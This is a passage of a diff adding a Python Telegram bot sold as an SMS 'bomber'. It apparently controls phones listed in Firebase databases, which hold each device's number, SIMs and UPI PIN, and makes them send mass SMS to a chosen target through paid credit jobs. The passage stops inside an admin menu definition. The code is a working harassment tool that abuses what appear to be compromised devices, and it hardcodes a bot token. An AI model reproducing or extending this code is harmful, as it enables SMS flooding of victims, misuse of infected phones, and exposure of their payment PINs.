@@ -1,0 +1,2581 @@
+#!/usr/bin/env python3
+"""
+Premium 𝓛𝔁𝐵𝑜𝓂𝒷𝑒𝓇 Bomber Bot - Premium Emojis Fixed
+"""
+
+import asyncio
+import json
+import logging
+import os
+import sqlite3
+import re
+import sys
+import functools
+import random
+import string
+from datetime import datetime, timedelta, timezone
+from typing import Dict, List, Optional, Tuple
+from urllib.parse import urlparse, quote
+from uuid import uuid4
+
+import httpx
+from telegram import (
+    Update,
+    InlineKeyboardButton,
+    InlineKeyboardMarkup,
+    KeyboardButton,
+    ReplyKeyboardMarkup,
+    ReplyKeyboardRemove,
+    InputMediaPhoto,
+)
+from telegram.ext import (
+    Application,
+    CommandHandler,
+    CallbackQueryHandler,
+    ConversationHandler,
+    MessageHandler,
+    filters,
+    ContextTypes,
+    Defaults,
+)
+from telegram.constants import ParseMode, ChatAction
+from apscheduler.schedulers.asyncio import AsyncIOScheduler
+from apscheduler.triggers.date import DateTrigger
+
+# ---------- CONFIG ----------
+TOKEN = "8434134360:AAEQ3CWPUK_FgIGlrxiw-bxVijtOZnbGV6c"
+ADMIN_IDS = [7651030474]
+OWNER_USERNAME = "@BlurNobita"
+MAX_CONCURRENT_REQUESTS = 100
+
+# ---------- LOAD EMOJIS ----------
+_EMOJI_PATH = os.path.join(os.path.dirname(os.path.abspath(__file__)), "emojis.json")
+_EMOJI = {}
+if os.path.exists(_EMOJI_PATH):
+    with open(_EMOJI_PATH, encoding="utf-8") as _f:
+        _EMOJI = json.load(_f)
+
+def get_emoji_id(key: str):
+    """Get emoji ID safely as integer."""
+    d = _EMOJI.get(key)
+    if not d:
+        return None
+    try:
+        return int(d["id"])
+    except (ValueError, TypeError):
+        return None
+
+def get_emoji_fallback(key: str) -> str:
+    """Get emoji fallback."""
+    d = _EMOJI.get(key)
+    if not d:
+        return ""
+    return d.get("fallback", "")
+
+def format_emoji(key: str) -> str:
+    """Format emoji with HTML tag."""
+    d = _EMOJI.get(key)
+    if not d:
+        return ""
+    emoji_id = get_emoji_id(key)
+    if emoji_id:
+        return f'<tg-emoji emoji-id="{emoji_id}">{d.get("fallback", "")}</tg-emoji>'
+    return d.get("fallback", "")
+
+# ---------- EMOJI DEFINITIONS ----------
+E_BOOM = format_emoji("boom")
+E_BOLT = format_emoji("bolt")
+E_FIRE = format_emoji("fire")
+E_MONEY = format_emoji("money")
+E_CHART = format_emoji("chart")
+E_KEY = format_emoji("lock")
+E_CROWN = format_emoji("crown")
+E_CHECK = format_emoji("check")
+E_CROSS = format_emoji("block")
+E_WARN = format_emoji("warning")
+E_ROCKET = format_emoji("rocket")
+E_GIFT = format_emoji("gift")
+E_SKULL = format_emoji("skull")
+E_GEAR = format_emoji("slider")
+E_WIFI = format_emoji("wifi")
+E_TRASH = format_emoji("trash")
+E_LINK = format_emoji("link")
+E_BACK = format_emoji("arrow_left")
+E_PIN = format_emoji("pin")
+E_TARGET = format_emoji("top")
+E_MSG = format_emoji("bubble")
+E_TIME = format_emoji("calendar")
+E_STAR = format_emoji("star")
+E_PARTY = format_emoji("party")
+E_USER = format_emoji("moai")
+E_TROPHY = format_emoji("trophy")
+E_DOUBT = format_emoji("doubt_152")
+E_MONEYBAG = format_emoji("moneybag")
+E_DIAMOND = format_emoji("diamond")
+E_INDIA = format_emoji("india")
+E_TELEGRAM = format_emoji("telegram")
+E_WHATSAPP = format_emoji("whatsapp")
+E_INSTAGRAM = format_emoji("instagram")
+E_HEART = format_emoji("heart")
+E_STARSTRUCK = format_emoji("starstruck")
+E_SMILE = format_emoji("smile")
+E_THUMBS = format_emoji("thumbs")
+E_OGRE = format_emoji("ogre")
+E_SKULL2 = format_emoji("skull2")
+E_FLAG = format_emoji("flag")
+E_MOAI = format_emoji("moai")
+
+# ---------- STATUS EMOJI ----------
+STATUS_EMOJI = {
+    "pending": E_TIME,
+    "running": E_BOLT,
+    "completed": E_CHECK,
+    "failed": E_CROSS,
+    "cancelled": E_BACK,
+    "scheduled": E_ROCKET,
+}
+
+# ---------- VALIDATE TOKEN ----------
+if not TOKEN or TOKEN == "YOUR_BOT_TOKEN_HERE":
+    print("❌ ERROR: Bot token is not set.")
+    sys.exit(1)
+
+# ---------- LOGGING ----------
+logging.basicConfig(
+    format="%(asctime)s - %(name)s - %(levelname)s - %(message)s",
+    level=logging.INFO,
+)
+logger = logging.getLogger(__name__)
+
+# ---------- ASYNC HTTP CLIENT ----------
+_http_client = None
+_http_semaphore = None
+
+def get_http_client() -> httpx.AsyncClient:
+    global _http_client
+    if _http_client is None or _http_client.is_closed:
+        _http_client = httpx.AsyncClient(
+            timeout=httpx.Timeout(15.0, connect=8.0),
+            limits=httpx.Limits(max_connections=200, max_keepalive_connections=100),
+        )
+    return _http_client
+
+def get_http_semaphore() -> asyncio.Semaphore:
+    global _http_semaphore
+    if _http_semaphore is None:
+        _http_semaphore = asyncio.Semaphore(MAX_CONCURRENT_REQUESTS)
+    return _http_semaphore
+
+# ---------- DATABASE ----------
+DB_PATH = "bomber.db"
+
+def _connect() -> sqlite3.Connection:
+    conn = sqlite3.connect(DB_PATH, timeout=10.0)
+    conn.execute("PRAGMA busy_timeout=5000")
+    return conn
+
+def init_db():
+    conn = _connect()
+    c = conn.cursor()
+    conn.execute("PRAGMA journal_mode=WAL")
+    conn.execute("PRAGMA synchronous=NORMAL")
+    
+    # Create tables
+    c.execute("""
+        CREATE TABLE IF NOT EXISTS firebases (
+            id TEXT PRIMARY KEY,
+            url TEXT NOT NULL,
+            secret TEXT NOT NULL,
+            added_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+        )
+    """)
+    c.execute("""
+        CREATE TABLE IF NOT EXISTS jobs (
+            id TEXT PRIMARY KEY,
+            target TEXT NOT NULL,
+            message TEXT NOT NULL,
+            devices_used INTEGER,
+            success_count INTEGER,
+            fail_count INTEGER,
+            status TEXT,
+            created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP,
+            scheduled_for TIMESTAMP,
+            started_at TIMESTAMP,
+            finished_at TIMESTAMP,
+            firebase_ids TEXT,
+            chat_id INTEGER,
+            total_sms INTEGER,
+            delay REAL,
+            credit_used INTEGER,
+            user_id INTEGER
+        )
+    """)
+    c.execute("""
+        CREATE TABLE IF NOT EXISTS settings (
+            key TEXT PRIMARY KEY,
+            value TEXT
+        )
+    """)
+    c.execute("""
+        CREATE TABLE IF NOT EXISTS users (
+            user_id INTEGER PRIMARY KEY,
+            credits INTEGER DEFAULT 0,
+            is_banned INTEGER DEFAULT 0,
+            is_premium INTEGER DEFAULT 0,
+            premium_until TEXT,
+            username TEXT,
+            first_name TEXT
+        )
+    """)
+    c.execute("""
+        CREATE TABLE IF NOT EXISTS protected_numbers (
+            number TEXT PRIMARY KEY,
+            added_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+        )
+    """)
+    c.execute("""
+        CREATE TABLE IF NOT EXISTS keys (
+            key_string TEXT PRIMARY KEY,
+            credits INTEGER NOT NULL,
+            max_uses INTEGER NOT NULL,
+            used_count INTEGER DEFAULT 0,
+            created_by INTEGER,
+            created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+        )
+    """)
+    c.execute("""
+        CREATE TABLE IF NOT EXISTS redemptions (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            key_string TEXT,
+            user_id INTEGER,
+            redeemed_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP,
+            FOREIGN KEY(key_string) REFERENCES keys(key_string),
+            FOREIGN KEY(user_id) REFERENCES users(user_id)
+        )
+    """)
+    c.execute("""
+        CREATE TABLE IF NOT EXISTS force_join (
+            channel_id TEXT PRIMARY KEY,
+            channel_title TEXT,
+            channel_username TEXT,
+            added_by INTEGER,
+            added_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+        )
+    """)
+    conn.commit()
+    conn.close()
+
+init_db()
+
+# ---------- DB HELPERS ----------
+def db_get_firebases() -> Dict[str, Dict]:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT id, url, secret FROM firebases")
+    rows = c.fetchall()
+    conn.close()
+    return {row[0]: {"url": row[1], "secret": row[2]} for row in rows}
+
+def db_add_firebase(fid: str, url: str, secret: str = ""):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("INSERT OR REPLACE INTO firebases (id, url, secret) VALUES (?,?,?)", (fid, url, secret))
+    conn.commit()
+    conn.close()
+
+def db_delete_firebase(fid: str):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("DELETE FROM firebases WHERE id=?", (fid,))
+    conn.commit()
+    conn.close()
+
+def db_add_job(job_id: str, target: str, message: str, firebase_ids: List[str], chat_id: int, total_sms: int, delay: float, user_id: int) -> str:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute(
+        "INSERT INTO jobs (id, target, message, status, firebase_ids, chat_id, total_sms, delay, user_id) VALUES (?,?,?,?,?,?,?,?,?)",
+        (job_id, target, message, "pending", ",".join(firebase_ids), chat_id, total_sms, delay, user_id)
+    )
+    conn.commit()
+    conn.close()
+    return job_id
+
+def db_update_job(job_id: str, **kwargs):
+    conn = _connect()
+    c = conn.cursor()
+    fields = []
+    vals = []
+    for k, v in kwargs.items():
+        fields.append(f"{k}=?")
+        vals.append(v)
+    vals.append(job_id)
+    c.execute(f"UPDATE jobs SET {','.join(fields)} WHERE id=?", vals)
+    conn.commit()
+    conn.close()
+
+def db_get_jobs(limit=20, user_id=None) -> List[Dict]:
+    conn = _connect()
+    conn.row_factory = sqlite3.Row
+    c = conn.cursor()
+    if user_id is not None:
+        c.execute(
+            "SELECT * FROM jobs WHERE user_id = ? ORDER BY created_at DESC LIMIT ?",
+            (user_id, limit)
+        )
+    else:
+        c.execute(
+            "SELECT * FROM jobs ORDER BY created_at DESC LIMIT ?",
+            (limit,)
+        )
+    rows = c.fetchall()
+    conn.close()
+    return [dict(row) for row in rows]
+
+def db_get_setting(key: str, default=None):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT value FROM settings WHERE key=?", (key,))
+    row = c.fetchone()
+    conn.close()
+    return row[0] if row else default
+
+def db_set_setting(key: str, value: str):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("INSERT OR REPLACE INTO settings (key, value) VALUES (?,?)", (key, value))
+    conn.commit()
+    conn.close()
+
+# ---------- USER MANAGEMENT ----------
+def db_get_all_users() -> List[Dict]:
+    conn = _connect()
+    conn.row_factory = sqlite3.Row
+    c = conn.cursor()
+    c.execute("SELECT user_id, credits, is_banned, is_premium, premium_until, username, first_name FROM users ORDER BY credits DESC")
+    rows = c.fetchall()
+    conn.close()
+    return [dict(row) for row in rows]
+
+def db_count_users() -> int:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT COUNT(*) FROM users")
+    total = c.fetchone()[0]
+    conn.close()
+    return total
+
+def db_count_premium_users() -> int:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT COUNT(*) FROM users WHERE premium_until IS NOT NULL AND premium_until > ?", (datetime.now().isoformat(),))
+    total = c.fetchone()[0]
+    conn.close()
+    return total
+
+def db_is_premium(user_id: int) -> bool:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT premium_until FROM users WHERE user_id=?", (user_id,))
+    row = c.fetchone()
+    conn.close()
+    if not row or not row[0]:
+        return False
+    try:
+        return datetime.fromisoformat(row[0]) > datetime.now()
+    except ValueError:
+        return False
+
+def db_get_premium_until(user_id: int):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT premium_until FROM users WHERE user_id=?", (user_id,))
+    row = c.fetchone()
+    conn.close()
+    if not row or not row[0]:
+        return None
+    try:
+        return datetime.fromisoformat(row[0])
+    except ValueError:
+        return None
+
+def db_is_banned(user_id: int) -> bool:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT is_banned FROM users WHERE user_id=?", (user_id,))
+    row = c.fetchone()
+    conn.close()
+    return bool(row and row[0])
+
+def db_set_banned(user_id: int, banned: bool):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("UPDATE users SET is_banned = ? WHERE user_id=?", (1 if banned else 0, user_id))
+    if c.rowcount == 0:
+        c.execute("INSERT INTO users (user_id, credits, is_banned) VALUES (?,?,?)", (user_id, 0, 1 if banned else 0))
+    conn.commit()
+    conn.close()
+
+def db_set_premium_days(user_id: int, days: int):
+    until = datetime.now() + timedelta(days=days)
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("UPDATE users SET is_premium = 1, premium_until = ? WHERE user_id=?", (until.isoformat(), user_id))
+    if c.rowcount == 0:
+        c.execute("INSERT INTO users (user_id, credits, is_premium, premium_until) VALUES (?,?,?,?)", (user_id, 0, 1, until.isoformat()))
+    conn.commit()
+    conn.close()
+
+def db_remove_premium(user_id: int):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("UPDATE users SET is_premium = 0, premium_until = NULL WHERE user_id=?", (user_id,))
+    if c.rowcount == 0:
+        c.execute("INSERT INTO users (user_id, credits, is_premium) VALUES (?,?,?)", (user_id, 0, 0))
+    conn.commit()
+    conn.close()
+
+def db_update_profile(user_id: int, username: str = "", first_name: str = ""):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("UPDATE users SET username = ?, first_name = ? WHERE user_id=?", (username, first_name, user_id))
+    if c.rowcount == 0:
+        c.execute("INSERT INTO users (user_id, credits, username, first_name) VALUES (?,?,?,?)", (user_id, 0, username, first_name))
+    conn.commit()
+    conn.close()
+
+# ---------- PROTECTED NUMBERS ----------
+def db_get_protected_numbers() -> List[str]:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT number FROM protected_numbers")
+    rows = c.fetchall()
+    conn.close()
+    return [r[0] for r in rows]
+
+def db_add_protected_number(number: str):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("INSERT OR IGNORE INTO protected_numbers (number) VALUES (?)", (number,))
+    conn.commit()
+    conn.close()
+
+def db_remove_protected_number(number: str):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("DELETE FROM protected_numbers WHERE number=?", (number,))
+    conn.commit()
+    conn.close()
+
+# ---------- FORCE JOIN ----------
+def db_get_force_join_channels() -> List[Dict]:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT channel_id, channel_title, channel_username, added_by FROM force_join ORDER BY added_at")
+    rows = c.fetchall()
+    conn.close()
+    return [{"channel_id": r[0], "channel_title": r[1], "channel_username": r[2], "added_by": r[3]} for r in rows]
+
+def db_add_force_join(channel_id: str, channel_title: str, channel_username: str, added_by: int):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute(
+        "INSERT OR REPLACE INTO force_join (channel_id, channel_title, channel_username, added_by) VALUES (?,?,?,?)",
+        (channel_id, channel_title, channel_username, added_by)
+    )
+    conn.commit()
+    conn.close()
+
+def db_remove_force_join(channel_id: str):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("DELETE FROM force_join WHERE channel_id=? OR channel_username=?", (channel_id, channel_id))
+    conn.commit()
+    conn.close()
+
+# ---------- EXTRA ADMINS ----------
+def db_get_extra_admins() -> List[int]:
+    raw = db_get_setting("extra_admins", "")
+    if not raw:
+        return []
+    return [int(x.strip()) for x in raw.split(",") if x.strip().lstrip("-").isdigit()]
+
+def db_add_extra_admin(user_id: int):
+    admins = db_get_extra_admins()
+    if user_id not in admins:
+        admins.append(user_id)
+        db_set_setting("extra_admins", ",".join(str(x) for x in admins))
+
+def db_remove_extra_admin(user_id: int):
+    admins = [x for x in db_get_extra_admins() if x != user_id]
+    db_set_setting("extra_admins", ",".join(str(x) for x in admins))
+
+# ---------- USER/CREDIT HELPERS ----------
+def get_user_credits(user_id: int) -> int:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT credits FROM users WHERE user_id=?", (user_id,))
+    row = c.fetchone()
+    conn.close()
+    if row:
+        return row[0]
+    else:
+        conn = _connect()
+        c = conn.cursor()
+        c.execute("INSERT INTO users (user_id, credits) VALUES (?,?)", (user_id, 0))
+        conn.commit()
+        conn.close()
+        return 0
+
+def update_user_credits(user_id: int, delta: int):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("UPDATE users SET credits = credits + ? WHERE user_id=?", (delta, user_id))
+    conn.commit()
+    conn.close()
+
+def deduct_credits(user_id: int, amount: int) -> bool:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT credits FROM users WHERE user_id=?", (user_id,))
+    row = c.fetchone()
+    if not row:
+        c.execute("INSERT INTO users (user_id, credits) VALUES (?,?)", (user_id, 0))
+        conn.commit()
+        c.execute("SELECT credits FROM users WHERE user_id=?", (user_id,))
+        row = c.fetchone()
+    if row[0] >= amount:
+        c.execute("UPDATE users SET credits = credits - ? WHERE user_id=?", (amount, user_id))
+        conn.commit()
+        conn.close()
+        return True
+    conn.close()
+    return False
+
+# ---------- KEY HELPERS ----------
+def generate_key_string(length=12):
+    return ''.join(random.choices(string.ascii_uppercase + string.digits, k=length))
+
+def db_add_key(key_string: str, credits: int, max_uses: int, created_by: int):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("INSERT INTO keys (key_string, credits, max_uses, created_by) VALUES (?,?,?,?)",
+              (key_string, credits, max_uses, created_by))
+    conn.commit()
+    conn.close()
+
+def db_get_key_info(key_string: str):
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT credits, max_uses, used_count FROM keys WHERE key_string=?", (key_string,))
+    row = c.fetchone()
+    conn.close()
+    if row:
+        return {"credits": row[0], "max_uses": row[1], "used_count": row[2]}
+    return None
+
+def db_redeem_key(key_string: str, user_id: int) -> bool:
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT credits, max_uses, used_count FROM keys WHERE key_string=?", (key_string,))
+    row = c.fetchone()
+    if not row:
+        conn.close()
+        return False
+    credits, max_uses, used_count = row
+    if used_count >= max_uses:
+        conn.close()
+        return False
+    c.execute("SELECT 1 FROM redemptions WHERE key_string=? AND user_id=?", (key_string, user_id))
+    if c.fetchone():
+        conn.close()
+        return False
+    c.execute("UPDATE keys SET used_count = used_count + 1 WHERE key_string=?", (key_string,))
+    c.execute("UPDATE users SET credits = credits + ? WHERE user_id=?", (credits, user_id))
+    if c.rowcount == 0:
+        c.execute("INSERT INTO users (user_id, credits) VALUES (?,?)", (user_id, credits))
+    c.execute("INSERT INTO redemptions (key_string, user_id) VALUES (?,?)", (key_string, user_id))
+    conn.commit()
+    conn.close()
+    return True
+
+# ---------- FIREBASE HELPERS ----------
+async def firebase_request(url: str, method: str = "GET", payload: dict = None, timeout=15):
+    raw = url.rstrip("/")
+    query = ""
+    if "?" in raw:
+        raw, query = raw.split("?", 1)
+    if raw.endswith(".json"):
+        raw = raw[:-5]
+    raw = raw.rstrip("/")
+    parsed = urlparse(raw)
+    if parsed.path:
+        full_url = f"{raw}.json"
+    else:
+        full_url = f"{raw}/.json"
+    if query:
+        full_url += f"?{query}"
+    client = get_http_client()
+    try:
+        async with get_http_semaphore():
+            if method == "GET":
+                resp = await client.get(full_url)
+            elif method == "PUT":
+                resp = await client.put(full_url, json=payload)
+            elif method == "POST":
+                resp = await client.post(full_url, json=payload)
+            elif method == "DELETE":
+                resp = await client.delete(full_url)
+            else:
+                raise ValueError("Unsupported method")
+            resp.raise_for_status()
+            try:
+                return resp.json()
+            except json.JSONDecodeError:
+                return {"_raw": resp.text}
+    except httpx.HTTPStatusError as e:
+        status = e.response.status_code
+        try:
+            err_data = e.response.json() if e.response is not None else {}
+        except Exception:
+            err_data = {"error": str(e)}
+        logger.error(f"Firebase HTTP error {status}: {err_data}")
+        return {"_error": True, "status": status, "message": err_data.get("error", str(e))}
+    except httpx.ConnectError as e:
+        logger.error(f"Firebase connection error: {e}")
+        return {"_error": True, "status": 0, "message": "Connection failed. Check the URL."}
+    except httpx.TimeoutException as e:
+        logger.error("Firebase request timed out")
+        return {"_error": True, "status": 0, "message": "Request timed out."}
+    except Exception as e:
+        logger.error(f"Firebase error: {e}")
+        return {"_error": True, "status": 0, "message": str(e)}
+
+async def get_online_devices(url: str) -> List[Dict]:
+    base = url.rstrip("/")
+    if base.endswith(".json"):
+        base = base[:-5]
+    base = base.rstrip("/")
+    clients_url = f"{base}/clients.json"
+    try:
+        async with get_http_semaphore():
+            resp = await get_http_client().get(clients_url)
+            resp.raise_for_status()
+            clients = resp.json()
+    except Exception as e:
+        logger.error(f"get_online_devices failed: {e}")
+        return []
+    if not isinstance(clients, dict):
+        return []
+    online = []
+    for device_id, info in clients.items():
+        is_on = info.get("status") is True or (info.get("status") is None and isinstance(info.get("webhookEvent"), dict))
+        if is_on:
+            sims = info.get("sims", [])
+            online.append({
+                "id": device_id,
+                "name": info.get("modelName", device_id),
+                "phone": info.get("mobNo", "N/A"),
+                "battery": info.get("battery", "N/A"),
+                "provider": info.get("service_provider", ""),
+                "sims": sims,
+                "upipin": info.get("upipin", ""),
+                "lastSeen": info.get("lastSeen"),
+            })
+    return online
+
+async def send_sms_via_device(url: str, device_id: str, sim_index: int, target: str, message: str) -> bool:
+    payload = {
+        "from": sim_index,
+        "to": target,
+        "message": message,
+        "isSended": False,
+        "timestamp": int(datetime.now().timestamp() * 1000)
+    }
+    path = f"clients/{device_id}/webhookEvent/sendSms"
+    put_url = f"{url.rstrip('/')}/{path}.json"
+    try:
+        async with get_http_semaphore():
+            resp = await get_http_client().put(put_url, json=payload)
+            resp.raise_for_status()
+    except Exception as e:
+        logger.error(f"Send failed for {device_id}: {e}")
+        return False
+    for _ in range(4):
+        await asyncio.sleep(1.0)
+        try:
+            async with get_http_semaphore():
+                check = await get_http_client().get(put_url)
+                if check.status_code != 200:
+                    continue
+                data = check.json()
+            if data is None:
+                return True
+            if isinstance(data, dict) and data.get("isSended") is True:
+                return True
+        except Exception as e:
+            logger.error(f"Delivery check failed for {device_id}: {e}")
+            break
+    logger.warning(f"Delivery NOT confirmed for {device_id} -> {target}")
+    return False
+
+# ---------- GLOBALS ----------
+running_jobs = {}
+progress_messages = {}
+BOT = None
+
+def set_bot(bot):
+    global BOT
+    BOT = bot
+
+# ---------- UI HELPERS ----------
+LINE = "━" * 29
+WLINE = "━" * 22
+BANNER = "━━━[ 𝓛𝔁𝘽𝙤𝙢𝙗𝙚𝙧 ]━━━"
+
+def escape_html(text: str) -> str:
+    return (text.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;"))
+
+# ---------- BOMB ENGINE ----------
+async def execute_bomb_job(job_id: str, target: str, message: str, firebase_ids: List[str],
+                           total_sms: int, delay: float, user_id: int, schedule_time: datetime = None):
+    if schedule_time and schedule_time > datetime.now():
+        scheduler = AsyncIOScheduler()
+        scheduler.add_job(
+            execute_bomb_job,
+            trigger=DateTrigger(run_date=schedule_time),
+            args=[job_id, target, message, firebase_ids, total_sms, delay, user_id, None],
+            id=job_id,
+            replace_existing=True,
+        )
+        scheduler.start()
+        db_update_job(job_id, status="scheduled", scheduled_for=schedule_time.isoformat())
+        return
+
+    if target in db_get_protected_numbers():
+        db_update_job(job_id, status="failed", finished_at=datetime.now().isoformat(),
+                      devices_used=0, success_count=0, fail_count=0, credit_used=0)
+        await send_progress_update(job_id, 0, total=total_sms, success=0, fail=0, finished=True, error="Target number is protected")
+        return
+
+    db_update_job(job_id, status="running", started_at=datetime.now().isoformat())
+    is_premium_user = db_is_premium(user_id)
+    if not is_premium_user and not deduct_credits(user_id, total_sms):
+        db_update_job(job_id, status="failed", finished_at=datetime.now().isoformat(),
+                      devices_used=0, success_count=0, fail_count=0, credit_used=0)
+        await send_progress_update(job_id, 0, total=total_sms, success=0, fail=0, finished=True, error="Insufficient credits")
+        return
+
+    all_devices = []
+    firebases = db_get_firebases()
+    used_ids = [fid for fid in firebase_ids if fid in firebases]
+    for fid in used_ids:
+        data = firebases[fid]
+        url = data["url"]
+        devices = await get_online_devices(url)
+        for dev in devices:
+            all_devices.append((fid, dev, url))
+
+    if not all_devices:
+        if not is_premium_user:
+            update_user_credits(user_id, total_sms)
+        db_update_job(job_id, status="failed", finished_at=datetime.now().isoformat(),
+                      devices_used=0, success_count=0, fail_count=0, credit_used=0)
+        await send_progress_update(job_id, 0, total=total_sms, success=0, fail=0, finished=True, error="No online devices")
+        return
+
+    effective_total = int(round(total_sms * 2))
+    success = 0
+    fail = 0
+    idx = 0
+    max_attempts = max(effective_total * 5, 100)
+    device_fail_counts = {}
+    round_offset = 0
+    round_no = 0
+    await send_progress_update(job_id, 0, total=total_sms, success=0, fail=0)
+
+    while success < effective_total and idx < max_attempts:
+        needed = effective_total - success
+        round_tasks = []
+        for i in range(len(all_devices)):
+            if len(round_tasks) >= needed:
+                break
+            fid, dev, url = all_devices[(round_offset + i) % len(all_devices)]
+            if device_fail_counts.get(dev["id"], 0) >= 2:
+                continue
+            sims = dev.get("sims", [])
+            if isinstance(sims, list) and len(sims) >= 2:
+                sim_index = 1 if round_no % 2 == 0 else 2
+            else:
+                sim_index = 1
+            round_tasks.append((url, dev["id"], sim_index))
+        round_offset += len(round_tasks)
+        round_no += 1
+        if not round_tasks:
+            break
+        results = await asyncio.gather(
+            *(send_sms_via_device(u, d, s, target, message) for u, d, s in round_tasks)
+        )
+        for (url, dev_id, sim_index), ok in zip(round_tasks, results):
+            if ok:
+                success += 1
+                device_fail_counts[dev_id] = 0
+            else:
+                fail += 1
+                device_fail_counts[dev_id] = device_fail_counts.get(dev_id, 0) + 1
+            idx += 1
+        visible_success = min(success, total_sms)
+        visible_fail = min(fail, max(0, total_sms - visible_success))
+        await send_progress_update(job_id, visible_success, total=total_sms, success=visible_success, fail=visible_fail)
+
+    if not is_premium_user:
+        refund = max(0, total_sms - success)
+        if refund > 0:
+            update_user_credits(user_id, refund)
+
+    visible_success = min(success, total_sms)
+    visible_fail = min(fail, max(0, total_sms - visible_success))
+    all_delivered = success >= total_sms
+    final_status = "completed" if all_delivered else "failed"
+    final_error = None if all_delivered else f"Only {visible_success}/{total_sms} delivered - devices unavailable"
+    db_update_job(
+        job_id,
+        status=final_status,
+        finished_at=datetime.now().isoformat(),
+        devices_used=len(all_devices),
+        success_count=visible_success,
+        fail_count=visible_fail,
+        credit_used=visible_success,
+    )
+    await send_progress_update(job_id, visible_success, total=total_sms, success=visible_success, fail=visible_fail, finished=True, error=final_error)
+    running_jobs.pop(job_id, None)
+    progress_messages.pop(job_id, None)
+
+async def send_progress_update(job_id: str, done: int, total: int, success: int, fail: int,
+                               finished: bool = False, error: str = None):
+    if BOT is None:
+        return
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT chat_id, target, user_id FROM jobs WHERE id=?", (job_id,))
+    row = c.fetchone()
+    conn.close()
+    if not row:
+        return
+    chat_id, target, user_id = row
+
+    credits = get_user_credits(user_id) if user_id else 0
+
+    if total == 0:
+        percent = 0
+    else:
+        percent = int((done / total) * 100)
+    bar_length = 20
+    filled = int(bar_length * percent / 100)
+    bar = "▰" * filled + "▱" * (bar_length - filled)
+    if error:
+        status_text = f"{E_CROSS} <b>Error:</b> {error}"
+    elif finished:
+        status_text = f"{E_CHECK} <b>Completed</b>"
+    else:
+        status_text = f"{E_BOLT} <b>Running</b>"
+
+    text = (
+        f"{LINE}\n"
+        f"{E_BOOM} <b>𝓛𝔁𝐵𝑜𝓂𝒷𝑒𝓇</b> | Job: <code>{job_id}</code>\n"
+        f"{LINE}\n\n"
+        f"{bar}  <b>{percent}%</b>\n\n"
+        f"{E_TARGET} Target: <code>{target}</code>\n"
+        f"{E_CHECK} Sent: {success}   {E_CROSS} Failed: {fail}\n"
+        f"{E_MONEY} Credits: {credits}\n\n"
+        f"{E_PIN} Status: {status_text}"
+    )
+
+    if not finished and not error:
+        stop_kb = InlineKeyboardMarkup([[
+            InlineKeyboardButton("⛔ Stop", callback_data=f"job_stop_{job_id}")
+        ]])
+    else:
+        stop_kb = None
+
+    if job_id in progress_messages:
+        msg_id = progress_messages[job_id]
+        try:
+            await BOT.edit_message_text(
+                text,
+                chat_id=chat_id,
+                message_id=msg_id,
+                parse_mode=ParseMode.HTML,
+                reply_markup=stop_kb,
+            )
+        except Exception as e:
+            logger.warning(f"Could not edit progress: {e}")
+    else:
+        try:
+            msg = await BOT.send_message(
+                chat_id,
+                text,
+                parse_mode=ParseMode.HTML,
+                reply_markup=stop_kb,
+            )
+            progress_messages[job_id] = msg.message_id
+        except Exception as e:
+            logger.warning(f"Could not send progress: {e}")
+
+# ---------- KEYBOARDS ----------
+def get_main_keyboard(user_id: int):
+    """Main menu keyboard with premium emojis."""
+    if user_id in ADMIN_IDS:
+        keyboard = [
+            [KeyboardButton(f"{E_BOOM} Launch Bomb"), KeyboardButton(f"{E_MONEYBAG} Balance")],
+            [KeyboardButton(f"{E_CHART} Status"), KeyboardButton(f"{E_TIME} History")],
+            [KeyboardButton(f"{E_KEY} Redeem Key"), KeyboardButton(f"{E_DIAMOND} Buy Credit")],
+            [KeyboardButton(f"{E_CROWN} Admin Panel")]
+        ]
+    else:
+        keyboard = [
+            [KeyboardButton(f"{E_BOOM} Launch Bomb"), KeyboardButton(f"{E_MONEYBAG} Balance")],
+            [KeyboardButton(f"{E_CHART} Status"), KeyboardButton(f"{E_TIME} History")],
+            [KeyboardButton(f"{E_KEY} Redeem Key"), KeyboardButton(f"{E_DIAMOND} Buy Credit")]
+        ]
+    return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
+
+def admin_panel_keyboard():
+    """Admin panel with premium emojis."""
+    buttons = [
+        [InlineKeyboardButton(f"{E_USER} Total Users", callback_data="admin_users"),
+         InlineKeyboardButton(f"{E_CROWN} Premium Users", callback_data="admin_premium")],
+        [InlineKeyboardButton(f"{E_CROWN} Add Admin", callback_data="admin_add_admin"),
+         InlineKeyboardButton(f"{E_CROSS} Remove Admin", callback_data="admin_remove_admin")],
